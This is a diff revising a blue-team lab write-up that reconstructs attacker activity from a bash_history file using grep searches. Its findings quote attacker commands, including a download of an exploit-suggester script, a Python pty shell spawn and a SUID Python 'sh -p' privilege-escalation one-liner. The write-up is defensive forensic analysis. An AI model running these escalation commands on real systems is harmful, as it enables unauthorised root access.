@@ -1,3 +1,4 @@
+﻿
 # Log Analysis - Privilege Escalation
 
 ## Challenge Information
@@ -16,34 +17,39 @@
 
 This challenge focuses on investigating a Linux shell history file to identify attacker activity, including user enumeration, script downloads, packet analysis tooling, file upload filter bypass, and a potential privilege escalation technique.
 
-The primary evidence source is the `bash_history` file recovered from the challenge archive.
+The primary evidence artifact is the `bash_history` file. The investigation uses recorded commands to reconstruct activity and identify potential security issues.
 
-The investigation uses command history to reconstruct the sequence of commands entered by the attacker. Shell history can provide useful investigative leads, but it does not independently prove that every command executed successfully.
+Shell history can provide useful investigative leads, but it does not independently prove that every command executed successfully.
 
 ## Evidence
 
-The challenge archive contains the following files:
+The challenge archive contains the following relevant artifact:
 
-- `bash_history` - primary command history evidence.
-- `BTLO.txt` - challenge instructions.
+- `bash_history` - command history used to investigate recorded activity.
 
 The archive password provided by the challenge is `btlo`.
 
 ### Evidence Preparation
 
-The archive can be extracted in Linux using:
+Extract the archive in Linux:
 
-    cd ~/Downloads
-    unzip -P btlo "Log File.zip"
-    ls -la
+```bash
+cd ~/Downloads
+unzip -P btlo "Log File.zip"
+ls -la
+```
 
-The file type can be checked with:
+Identify the file type:
 
-    file bash_history
+```bash
+file bash_history
+```
 
-The number of recorded lines can be checked with:
+Count the recorded lines:
 
-    wc -l bash_history
+```bash
+wc -l bash_history
+```
 
 ## Investigation Methodology
 
@@ -53,12 +59,16 @@ The investigation uses targeted searches to identify commands associated with sp
 
 Search for navigation into home directories:
 
-    grep -n "cd /home" bash_history
+```bash
+grep -n "cd /home" bash_history
+```
 
 Relevant output:
 
-    19: cd /home
-    21: cd /home/daniel/
+```text
+19: cd /home
+21: cd /home/daniel/
+```
 
 Finding: the history contains a reference to the `daniel` home directory.
 
@@ -66,23 +76,31 @@ Finding: the history contains a reference to the `daniel` home directory.
 
 Search for common command-line download utilities:
 
-    grep -n "wget\|curl" bash_history
+```bash
+grep -n "wget\|curl" bash_history
+```
 
 Relevant output:
 
-    32: wget https://raw.githubusercontent.com/mzet-/linux-exploit-suggester/master/linux-exploit-suggester.sh -O les.sh
+```text
+32: wget https://raw.githubusercontent.com/mzet-/linux-exploit-suggester/master/linux-exploit-suggester.sh -O les.sh
+```
 
-Finding: the attacker attempted to download `linux-exploit-suggester.sh` and save it locally as `les.sh`.
+Finding: a command attempted to download `linux-exploit-suggester.sh` and save it locally as `les.sh`.
 
 ### 3. Identify Packet Analysis Tools
 
 Search for common packet analysis utilities:
 
-    grep -n "tcpdump\|wireshark\|tshark" bash_history
+```bash
+grep -n "tcpdump\|wireshark\|tshark" bash_history
+```
 
 Relevant output:
 
-    47: tcpdump
+```text
+47: tcpdump
+```
 
 Finding: `tcpdump` appears in the command history.
 
@@ -90,31 +108,41 @@ Finding: `tcpdump` appears in the command history.
 
 Inspect the final commands and search for PHP-related extensions:
 
-    tail -5 bash_history
-    grep -n "\.phtml\|\.php" bash_history
+```bash
+tail -5 bash_history
+grep -n "\.phtml\|\.php" bash_history
+```
 
 Relevant output:
 
-    63: rm /var/www/html/uploads/x.phtml
+```text
+63: rm /var/www/html/uploads/x.phtml
+```
 
-Finding: the history references a file named `x.phtml` in the web application's uploads directory. The recorded removal command is consistent with the challenge's `.phtml` upload-filter-bypass finding.
+Finding: the history references a file named `x.phtml` in the web application's uploads directory. This is consistent with the challenge's `.phtml` upload-filter-bypass finding.
+
+The recorded removal command does not independently establish that the file was successfully uploaded or executed.
 
 ### 5. Investigate the Python Privilege Escalation Technique
 
 Search for Python-related commands:
 
-    grep -n "python" bash_history
+```bash
+grep -n "python" bash_history
+```
 
 Relevant output:
 
-    25: find / -name python*
-    26: python
-    27: python -c 'import pty; pty.spawn("/bin/sh")'
-    62: ./usr/bin/python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
+```text
+25: find / -name python*
+26: python
+27: python -c 'import pty; pty.spawn("/bin/sh")'
+62: ./usr/bin/python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
+```
 
 The final command invokes Python to start a shell using the `-p` option.
 
-On Linux, the `-p` option for a shell such as `sh` requests that privileged execution is preserved rather than discarded. This is consistent with an attempt to exploit a SUID-enabled Python binary.
+On Linux, the `-p` option for a shell such as `sh` requests that privileged execution is preserved rather than discarded. This behavior is consistent with an attempt to exploit a SUID-enabled Python executable.
 
 The challenge identifies the misconfiguration as SUID.
 
@@ -163,13 +191,11 @@ These findings describe activity recorded in the available shell history. They d
 
 ## Linux Privilege Escalation Investigation Flow
 
-The diagram below groups the observations recorded in the `bash_history` evidence into investigative categories. It does not represent a confirmed attack timeline.
+The diagram groups observations from the `bash_history` artifact into investigative categories. It does not represent a confirmed attack timeline.
 
 ```mermaid
 flowchart TD
-    A["bash_history evidence<br/>Findings transcribed from challenge notes"]
-
-    A --> B["User / environment discovery"]
+    A["bash_history evidence"] --> B["User and environment discovery"]
     B --> B1["cd /home/daniel/"]
 
     A --> C["Tool acquisition attempt"]
@@ -179,17 +205,13 @@ flowchart TD
     D --> D1["tcpdump command recorded"]
 
     A --> E["Web application activity"]
-    E --> E1["rm .../uploads/x.phtml recorded"]
+    E --> E1["Removal of x.phtml recorded"]
 
     A --> F["Potential privilege escalation"]
     F --> F1["Python executable"]
     F1 --> F2["sh -p"]
-    F2 --> F3["SUID misconfiguration<br/>Challenge finding; not independently verified"]
-    F3 --> G["Root-level access<br/>Not independently confirmed"]
-
-    style A fill:#263b55,color:#fff
-    style F3 fill:#7b3030,color:#fff
-    style G fill:#7b3030,color:#fff
+    F2 --> F3["SUID misconfiguration identified by challenge"]
+    F3 --> G["Root-level access not independently confirmed"]
 ```
 
 ## Key Indicators
@@ -205,17 +227,15 @@ flowchart TD
 
 ## Limitations and Evidence Notes
 
-- The findings are based on the challenge notes and the recorded command-history output.
-- The original `bash_history` file was not independently reacquired and re-analyzed as part of this repository documentation.
+- The findings are based on the `bash_history` artifact and the recorded command-history output.
 - Shell history does not guarantee that a command completed successfully.
 - The presence of `daniel` in a path does not independently prove that the account was active or compromised.
 - The download command demonstrates an attempt to retrieve a script, not proof that the download succeeded or that the script was executed.
 - The appearance of `tcpdump` does not establish that packet capture was successfully performed.
 - The `.phtml` removal command does not independently prove that the file was successfully uploaded or executed.
-- The SUID finding is the challenge's identified answer. Confirmation would require the original Python binary's ownership and permission metadata.
+- The SUID finding is the challenge's identified answer. Confirmation would require the Python binary's ownership and permission metadata.
 - The available history does not independently prove successful root-level access.
-
-No live exploitation or execution of the referenced commands was performed for this documentation.
+- No live exploitation or execution of the referenced commands was performed for this documentation.
 
 ## Learning Outcomes
 
@@ -238,7 +258,3 @@ The investigation of `bash_history` revealed a sequence of commands consistent w
 The challenge's identified privilege escalation technique is an SUID misconfiguration involving the Python binary.
 
 The investigation also highlights an important DFIR principle: command history is valuable evidence, but conclusions about successful execution and compromise should be corroborated with filesystem metadata, authentication records, process information, and other available system logs.
-
-## Screenshot
-
-![BTLO Log Analysis - Privilege Escalation](Screenshot_19.png)
